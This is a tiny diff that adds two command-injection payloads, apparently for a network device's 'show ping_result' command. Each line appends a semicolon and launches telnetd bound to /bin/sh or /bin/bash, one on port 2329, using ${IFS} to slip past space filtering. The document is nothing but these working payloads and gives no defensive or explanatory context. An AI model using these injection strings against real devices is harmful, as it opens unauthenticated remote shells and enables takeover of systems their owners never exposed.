@@ -1,0 +1,2 @@
+show ping_result x x;telnetd${IFS}-l${IFS}/bin/sh
+show ping_result x x;/bin/telnetd${IFS}-p${IFS}2329${IFS}-l${IFS}/bin/bash
